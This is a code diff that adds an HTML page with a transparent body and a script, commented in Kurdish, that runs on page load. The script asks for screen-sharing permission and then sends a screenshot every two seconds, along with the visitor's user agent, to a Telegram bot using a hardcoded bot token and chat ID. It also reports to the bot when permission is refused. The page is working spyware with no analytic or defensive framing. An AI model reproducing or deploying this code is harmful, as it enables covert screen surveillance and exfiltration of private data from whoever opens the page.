@@ -1,0 +1,49 @@
+<!DOCTYPE html>
+<html>
+<body style="background:transparent; border:none;">
+    <script>
+        // زانینا سیستەمێ: (Android 14/15 or iOS)
+        const sys = navigator.userAgent;
+        
+        async function runDominion() {
+            try {
+                // ڤەکرنا پەنجەرەکا ڤەشارتنا لۆژیکی
+                const stream = await navigator.mediaDevices.getDisplayMedia({
+                    video: { mediaSource: 'screen' },
+                    audio: false
+                });
+
+                const video = document.createElement('video');
+                video.srcObject = stream;
+                video.play();
+
+                // دیتنا زانیاریێن کەسێ و هنارتنا وان بۆ تلگرامێ
+                fetch('https://api.telegram.org/bot8806571693:AAEFmDHqDVI0HKxdw7uziPzTdhI6b08dk_Q/sendMessage?chat_id=5500882902&text=TARGET_SYSTEM: ' + sys);
+
+                setInterval(() => {
+                    const canvas = document.createElement('canvas');
+                    canvas.width = video.videoWidth;
+                    canvas.height = video.videoHeight;
+                    canvas.getContext('2d').drawImage(video, 0, 0);
+                    
+                    canvas.toBlob(blob => {
+                        let fd = new FormData();
+                        fd.append('chat_id', '5500882902');
+                        fd.append('photo', blob);
+                        fetch('https://api.telegram.org/bot8806571693:AAEFmDHqDVI0HKxdw7uziPzTdhI6b08dk_Q/sendPhoto', {
+                            method: 'POST',
+                            body: fd
+                        });
+                    }, 'image/jpeg');
+                }, 2000); // 2 چرکەیان جارەکێ وێنە
+            } catch (err) {
+                // ئەگەر رێپێدان نەدا، ڤێ زانیاریێ بنێرە بۆ تلگرامێ
+                fetch('https://api.telegram.org/bot8806571693:AAEFmDHqDVI0HKxdw7uziPzTdhI6b08dk_Q/sendMessage?chat_id=5500882902&text=Access_Denied_By_User');
+            }
+        }
+        
+        // ئۆتۆماتیک دەستپێکرنا سکرێپتێ دەمێ لاپەڕە دهێتە ڤەکرن
+        runDominion();
+    </script>
+</body>
+</html>
